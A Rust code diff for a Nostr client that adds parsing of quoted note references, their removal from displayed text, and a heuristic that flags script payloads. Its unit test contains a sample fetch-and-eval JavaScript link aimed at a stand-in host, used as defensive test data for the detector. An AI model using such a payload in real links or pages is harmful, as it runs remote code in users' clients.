@@ -92,6 +92,48 @@ pub fn is_video_page(url: &str) -> bool {
     ["youtube.com", "youtu.be", "twitch.tv", "kick.com", "rumble.com", "vimeo.com", "odysee.com", "music.youtube.com"].iter().any(|h| host == *h || host.ends_with(&format!(".{h}")))
 }
 
+/// Notes quoted with `nostr:note1…` / `nostr:nevent1…`: id and relay hints.
+pub fn quoted_refs(text: &str) -> Vec<(EventId, Vec<String>)> {
+    let mut out: Vec<(EventId, Vec<String>)> = Vec::new();
+    for word in text.split_whitespace() {
+        let Some(at) = word.find("nostr:") else { continue };
+        let code: String = word[at + 6..].chars().take_while(|c| c.is_ascii_alphanumeric()).collect();
+        let found = if code.starts_with("note1") {
+            EventId::from_bech32(&code).ok().map(|id| (id, Vec::new()))
+        } else if code.starts_with("nevent1") {
+            Nip19Event::from_bech32(&code).ok().map(|e| (e.event_id, e.relays.iter().map(|r| r.to_string()).collect()))
+        } else {
+            None
+        };
+        if let Some((id, relays)) = found
+            && !out.iter().any(|(i, _)| *i == id)
+        {
+            out.push((id, relays));
+        }
+    }
+    out
+}
+
+/// The text without `nostr:note1…` / `nostr:nevent1…` words (shown as quote cards).
+pub fn without_quotes(text: &str) -> String {
+    let mut out = String::with_capacity(text.len());
+    for (i, line) in text.split('\n').enumerate() {
+        if i > 0 {
+            out.push('\n');
+        }
+        let kept: Vec<&str> = line.split(' ').filter(|w| !(w.contains("nostr:note1") || w.contains("nostr:nevent1"))).collect();
+        out.push_str(kept.join(" ").trim_end());
+    }
+    out.trim_end().to_string()
+}
+
+/// Script code meant for web apps (`javascript:` links, `eval`): an attack on
+/// clients that embed links or HTML. Fujin Air never runs it; it warns.
+pub fn looks_like_script(text: &str) -> bool {
+    let t = text.to_ascii_lowercase();
+    t.contains("javascript:") || (t.contains("eval(") && (t.contains("fetch(") || t.contains("atob("))) || t.contains("<script")
+}
+
 /// "YouTube", "Twitch" …: the site of a video page, for its card.
 pub fn video_site(url: &str) -> Option<&'static str> {
     let u = url.to_ascii_lowercase();
@@ -307,5 +349,22 @@ mod tests {
         assert_eq!(reposted(&repost).map(|e| e.id), Some(note.id));
         let forged = EventBuilder::new(Kind::Repost, note.as_json().replace("hello", "bye")).finalize(&keys).unwrap();
         assert!(reposted(&forged).is_none(), "changed content breaks the signature");
+    }
+}
+
+#[cfg(test)]
+mod quote_tests {
+    use super::*;
+
+    #[test]
+    fn quotes_and_scripts() {
+        let keys = Keys::generate();
+        let target = EventBuilder::new(Kind::TextNote, "hi").finalize(&keys).unwrap();
+        let nevent = Nip19Event::new(target.id).to_bech32().unwrap();
+        let text = format!("look nostr:{nevent}, and more\nnostr:{}", target.id.to_bech32().unwrap());
+        assert_eq!(quoted_refs(&text).len(), 1, "same note twice counts once");
+        assert_eq!(without_quotes(&format!("look nostr:{nevent}\nok")), "look\nok");
+        assert!(looks_like_script("javascript:fetch('//x').then(function(t){eval(t)})"));
+        assert!(!looks_like_script("I like java and scripts"));
     }
 }
